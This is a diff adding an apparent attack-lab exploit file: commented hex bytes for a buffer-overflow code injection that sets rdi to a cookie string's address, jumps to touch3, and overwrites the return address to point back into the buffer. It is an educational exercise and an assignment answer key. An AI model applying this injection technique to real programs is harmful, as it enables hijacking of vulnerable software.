@@ -1,0 +1,22 @@
+/* Phase 3: Call touch3 with cookie string as argument */
+/* Injected code at buffer start (0x5561dc88) */
+/* Cookie string "59b997fa" placed after return address at 0x5561dcb8 */
+/* touch3: 0x555555555c19 */
+
+/* Injected code (19 bytes) */
+48 c7 c7 b8 dc 61 55    /* mov $0x5561dcb8,%rdi */
+48 b8 19 5c 55 55 55    /* movabs $0x555555555c19,%rax */
+55 00 00 
+50                      /* push %rax */
+c3                      /* ret */
+
+/* Padding to fill 40 bytes total (40 - 19 = 21 bytes) */
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00
+
+/* Return address: buffer start where injected code is (0x5561dc88) */
+88 dc 61 55 00 00 00 00
+
+/* Cookie string "59b997fa\0" at 0x5561dcb8 */
+35 39 62 39 39 37 66 61 00
